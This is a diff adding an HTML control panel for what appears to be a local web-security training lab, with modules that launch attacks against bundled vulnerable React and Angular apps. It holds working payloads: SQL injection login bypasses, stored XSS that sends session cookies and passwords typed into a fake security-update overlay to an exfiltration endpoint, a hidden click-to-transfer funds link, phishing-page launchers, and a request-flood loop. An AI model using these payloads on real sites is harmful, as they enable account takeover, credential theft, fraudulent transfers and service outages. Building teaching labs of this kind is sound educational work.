@@ -1,0 +1,388 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Master Exploit Control - Security Lab</title>
+    <style>
+        body {
+            margin: 0;
+            background: #080808;
+            color: #00ff41;
+            font-family: 'Consolas', 'Courier New', monospace;
+            padding: 20px;
+            overflow-x: hidden;
+        }
+
+        .header {
+            border-bottom: 2px solid #00ff41;
+            padding: 15px;
+            margin-bottom: 30px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            background: rgba(0, 255, 65, 0.05);
+        }
+
+        .main-container {
+            display: grid;
+            grid-template-columns: 350px 1fr;
+            gap: 25px;
+            max-width: 1400px;
+            margin: 0 auto;
+        }
+
+        .panel {
+            border: 1px solid #00ff41;
+            padding: 25px;
+            border-radius: 12px;
+            background: rgba(0, 20, 0, 0.8);
+            box-shadow: 0 0 20px rgba(0, 255, 65, 0.1);
+        }
+
+        .tab-nav {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 25px;
+            border-bottom: 1px solid #333;
+            padding-bottom: 15px;
+        }
+
+        .tab {
+            padding: 10px 15px;
+            cursor: pointer;
+            border: 1px solid #00ff41;
+            flex: 1;
+            text-align: center;
+            font-size: 13px;
+            transition: 0.3s;
+            background: transparent;
+        }
+
+        .tab.active {
+            background: #00ff41;
+            color: #000;
+            font-weight: bold;
+        }
+
+        .tab:hover:not(.active) {
+            background: rgba(0, 255, 65, 0.2);
+        }
+
+        select,
+        input,
+        textarea {
+            background: #111;
+            color: #00ff41;
+            border: 1px solid #00ff41;
+            padding: 12px;
+            width: 100%;
+            box-sizing: border-box;
+            margin-bottom: 20px;
+            border-radius: 4px;
+        }
+
+        .btn {
+            background: #00ff41;
+            color: #000;
+            border: none;
+            padding: 15px;
+            width: 100%;
+            cursor: pointer;
+            font-weight: bold;
+            font-size: 14px;
+            text-transform: uppercase;
+            transition: 0.2s;
+        }
+
+        .btn:hover {
+            background: #00cc33;
+            box-shadow: 0 0 15px rgba(0, 255, 65, 0.4);
+        }
+
+        .log-window {
+            height: 480px;
+            overflow-y: auto;
+            background: #050505;
+            border: 1px solid #333;
+            padding: 15px;
+            font-size: 13px;
+            line-height: 1.5;
+            border-radius: 8px;
+        }
+
+        .mod-content h3 {
+            margin-top: 0;
+            color: #fff;
+            border-left: 4px solid #00ff41;
+            padding-left: 10px;
+        }
+
+        code {
+            background: #222;
+            padding: 2px 5px;
+            border-radius: 3px;
+            color: #ffb86c;
+        }
+
+        .status-box {
+            background: rgba(0, 255, 65, 0.05);
+            padding: 10px;
+            border: 1px dashed #00ff41;
+            margin-top: 15px;
+            font-size: 12px;
+        }
+    </style>
+</head>
+
+<body>
+    <div class="header">
+        <div class="header">
+            <h1 style="margin:0; font-size: 24px;">CYBER EXPLOIT LAB - MASTER PORTAL</h1>
+        </div>
+    </div>
+
+    <div class="main-container">
+        <!-- Sidebar: Configuration -->
+        <div class="sidebar">
+            <div class="panel">
+                <h3 style="color: #fff;">GLOBAL SETUP</h3>
+
+                <label>Victim Frontend Target</label>
+                <select id="active-target">
+                    <option value="3000">REACT_APP (PORT 3000)</option>
+                    <option value="4200">ANGULAR_APP (PORT 4200)</option>
+                </select>
+
+
+                <button class="btn" style="background: #3498db; color: white;" onclick="toggleLabSecurity()">🛡️ TOGGLE
+                    SECURITY MODE</button>
+
+                <div class="status-box">
+                    Current Mode: <span id="current-mode-status" style="font-weight: bold;">VULNERABLE</span>
+                </div>
+
+                <div style="margin-top: 30px; padding-top: 20px; border-top: 1px solid #333;">
+                    <h3 style="color: #ff9800; font-size: 16px;">⚙️ LAB CONTROL</h3>
+                    <button class="btn" style="background: #ff9800; color: #000;" onclick="resetSystem()">SYSTEM
+                        RESET</button>
+                    <p style="font-size: 11px; color: #666; margin-top: 10px;">Wipe DB and restore balances.</p>
+                </div>
+            </div>
+        </div>
+
+        <!-- Main Workspace: Exploit Modules -->
+        <div class="workspace">
+            <div class="panel">
+                <div class="tab-nav">
+                    <div class="tab active" onclick="switchMod('sqli', this)">SQL INJECTION</div>
+                    <div class="tab" onclick="switchMod('xss', this)">STORED XSS</div>
+                    <div class="tab" onclick="switchMod('csrf', this)">MASTER CSRF</div>
+                    <div class="tab" onclick="switchMod('dos', this)">DOS</div>
+                </div>
+
+                <!-- SQL Injection Module -->
+                <div id="mod-sqli" class="mod-content">
+                    <h3>SQL Injection Bypass</h3>
+                    <p style="color: #aaa;">Break the authentication logic by injecting SQL commands.</p>
+                    <label>Payload preset</label>
+                    <select id="sqli-payload" onchange="launchSQLi()">
+                        <option value="" disabled selected>-- Select an Exploit --</option>
+                        <option value="admin' OR '1'='1">Admin Hijack: admin' OR '1'='1</option>
+                        <option value="' OR '1'='1' OR '">Universal Bypass: ' OR '1'='1'</option>
+                    </select>
+                    <button class="btn" style="background: #e74c3c; color: white;" onclick="launchSQLi()">PRE-LOAD
+                        PAYLOAD</button>
+                </div>
+
+                <!-- XSS Module -->
+                <div id="mod-xss" class="mod-content" style="display:none;">
+                    <h3>Persistent Payload Injector</h3>
+                    <p style="color: #aaa;">Inject a script that executes for every user visiting the community wall.
+                    </p>
+                    <label>Exploit Payload</label>
+                    <select id="xss-payload">
+                        <option
+                            value="<div style='position:fixed;top:0;left:0;width:100%;height:40px;background:red;color:white;text-align:center;line-height:40px;font-weight:bold;z-index:9999;'>🚨 VULNERABILITY_FIX_PENDING: XSS_SUCCESS 🚨</div>">
+                            Banner Hijacker</option>
+                        <option
+                            value="<a href='#' onclick=&quot;fetch('http://localhost:5000/api/transfer', {method:'POST', credentials: 'include', headers:{'Content-Type':'application/json'}, body:JSON.stringify({to:'Phisher', amount:2500})}).then(()=>alert('CLICK-JACK: Fund Transfer Triggered!'))&quot; style='color:blue;text-decoration:underline;'>Download Your Gift Voucher Here!</a>">
+                            Malicious Link (Click-to-Transfer)</option>
+                        <option value="<img src=x onerror=&quot;fetch('http://localhost:5000/api/exfiltrate?COOKIE_STOLEN='+encodeURIComponent(document.cookie))&quot;>">
+                            Cookie Stealer (Session Hijack)</option>
+                        <option
+                            value="<div style='position:fixed;top:0;left:0;width:100%;height:100%;background:white;color:black;z-index:99999;display:flex;flex-direction:column;align-items:center;justify-content:center;'><h2>Security Update Required</h2><p>Please re-verify your password</p><input type='password' placeholder='Password' id='f-pw' style='padding:10px;border:1px solid #ccc'><br><button onclick='const pw=encodeURIComponent(document.getElementById(&quot;f-pw&quot;).value); fetch(&quot;http://localhost:5000/api/exfiltrate?Password%20Stolen=&quot;+pw).then(()=>location.reload())'>Verify</button></div>">
+                            Phishing Overlay (Credential Harvester)</option>
+                    </select>
+                    <label>Custom Vector</label>
+                    <textarea id="xss-custom" placeholder="<script>..."></textarea>
+                    <button class="btn" onclick="launchXSS()">INJECT INTO LIVE FEED</button>
+                </div>
+
+                <!-- CSRF Module -->
+                <div id="mod-csrf" class="mod-content" style="display:none;">
+                    <h3>Social Engineering Phishing Hub</h3>
+                    <p style="color: #aaa;">Simulate a phishing attack to trigger unauthorized transfers.</p>
+                    <div style="display:grid; grid-template-columns: 1fr 1fr; gap:15px;">
+                        <button class="btn" style="background: #c0392b; color: white;" onclick="openPhish('fund')">Bank
+                            Alert Page</button>
+                        <button class="btn" style="background: #27ae60; color: white;" onclick="openPhish('gift')">Gift
+                            Winner Page</button>
+                    </div>
+                </div>
+
+                <!-- DoS Module -->
+                <div id="mod-dos" class="mod-content" style="display:none;">
+                    <h3>DOS Simulator</h3>
+                    <p style="color: #aaa;">Stress test the authentication endpoint with rapid traffic.</p>
+                    <button class="btn" id="dos-btn" onclick="toggleDOS()">START FLOOD</button>
+                    <div id="flood-stats" style="margin-top: 15px; font-weight: bold; font-family: monospace;">Requests
+                        Sent: 0</div>
+                </div>
+
+                <div class="log-window" id="term-logs" style="margin-top: 30px;">
+                    <span style="color: #888;">[SYSTEM INITIALIZED] Ready for operator input...</span>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        let dosRunning = false;
+        let dosCount = 0;
+
+        function log(msg, success = false) {
+            const term = document.getElementById('term-logs');
+            const color = success ? '#00ff41' : '#fff';
+            term.innerHTML += `<br/><span style="color: ${color}">> ${msg}</span>`;
+            term.scrollTop = term.scrollHeight;
+        }
+
+        function switchMod(mod, el) {
+            document.querySelectorAll('.mod-content').forEach(c => c.style.display = 'none');
+            document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+            document.getElementById('mod-' + mod).style.display = 'block';
+            el.classList.add('active');
+            log(`MODULE_LOADED: ${mod.toUpperCase()}`);
+        }
+
+        async function toggleLabSecurity() {
+            log("SECURITY: Contacting backend to toggle mode...");
+            try {
+                const res = await fetch('/api/toggle-security', { method: 'POST' });
+                const data = await res.json();
+                document.getElementById('current-mode-status').innerText = data.mode;
+                document.getElementById('current-mode-status').style.color = data.mode === 'SECURE' ? '#3498db' : '#00ff41';
+                log(`SECURITY: Mode updated to [${data.mode}]`, true);
+                alert(`Security Policy Updated: ${data.mode}`);
+            } catch (e) { log("ERROR: Backend unreachable."); }
+        }
+
+        function launchSQLi() {
+            const payload = document.getElementById('sqli-payload').value;
+            const targetPort = document.getElementById('active-target').value;
+            // 🛡️ REFINED UX: Pre-fill the payload into the Victim's Login form
+            const victimUrl = `http://localhost:${targetPort}?u=${encodeURIComponent(payload)}`;
+
+            log(`SQLi: Pre-loading payload [${payload}] into Victim app...`);
+            window.open(victimUrl, '_blank');
+        }
+
+        async function launchXSS() {
+            const custom = document.getElementById('xss-custom').value.trim();
+            const payload = custom || document.getElementById('xss-payload').value;
+
+            if (!payload) {
+                log("ERROR: No payload selected.");
+                return;
+            }
+
+            log(`XSS: Dispatching payload of length ${payload.length}...`);
+            try {
+                const res = await fetch('/api/messages', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ user: 'Attacker', text: payload })
+                });
+                const data = await res.json();
+                if (data.success) {
+                    log(`INJECTED: Success! Refresh your Victim Dashboard.`, true);
+                } else {
+                    log(`FAILED: ${data.message || 'Server error'}`);
+                }
+            } catch (e) { log(`ERROR: Connection to /api/messages lost.`); }
+        }
+
+        function openPhish(type) {
+            const port = document.getElementById('active-target').value;
+            const page = type === 'fund' ? 'bank-alert.html' : 'gift-winner.html';
+            window.open('attacker/' + page + '?target=' + port, '_blank');
+            log(`SOCIAL_ENG: Phishing page [${page}] dispatched to victim.`);
+        }
+
+        async function toggleDOS() {
+            dosRunning = !dosRunning;
+            const btn = document.getElementById('dos-btn');
+            btn.innerText = dosRunning ? 'STOP FLOOD' : 'START FLOOD';
+            btn.style.background = dosRunning ? '#ff0000' : '#00ff41';
+
+            if (dosRunning) {
+                log(`FLOOD: Initializing high-volume auth-stress test...`);
+                while (dosRunning) {
+                    fetch(`http://localhost:5000/api/login`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ username: 'bot', password: 'pw' })
+                    }).catch(() => { });
+                    dosCount++;
+                    document.getElementById('flood-stats').innerText = `Requests Sent: ${dosCount}`;
+                    await new Promise(r => setTimeout(r, 20));
+                }
+            } else { log('FLOOD: Traffic generation halted.'); }
+        }
+
+        async function resetSystem() {
+            if (!confirm("Clear database and reset user profiles?")) return;
+            log("RESET: Purging attack logs and restoring defaults...");
+            try {
+                const res = await fetch('/api/reset', { method: 'POST' });
+                const data = await res.json();
+                
+                // Clear the logs and the memory count
+                document.getElementById('term-logs').innerHTML = '<span style="color: #888;">[SYSTEM RESET] Logs purged. Ready...</span>';
+                lastDataCount = 0;
+                
+                log("CLEANUP: Database state restored successfully.", true);
+                alert("Lab State Reset Complete.");
+            } catch (e) { log("ERROR: Reset failed."); }
+        }
+
+        let lastDataCount = 0;
+
+        async function pollStolenData() {
+            try {
+                const res = await fetch('/api/get-stolen-data');
+                const data = await res.json();
+                if (data.length > lastDataCount) {
+                    for (let i = lastDataCount; i < data.length; i++) {
+                        const item = data[i];
+                        const icon = item.type === 'COOKIE_STOLEN' ? '🍪' : '🚨';
+                        const label = item.type === 'COOKIE_STOLEN' ? 'COOKIE_STOLEN' : 'PASSWORD_STOLEN';
+                        log(`${icon} ${label}: ${item.content}`, true);
+                    }
+                    lastDataCount = data.length;
+                }
+            } catch (e) { }
+        }
+
+        setInterval(pollStolenData, 2000);
+
+        setInterval(() => {
+            const blink = document.getElementById('status-blink');
+            if (blink) blink.style.opacity = blink.style.opacity == '0' ? '1' : '0';
+        }, 800);
+    </script>
+</body>
+
+</html>
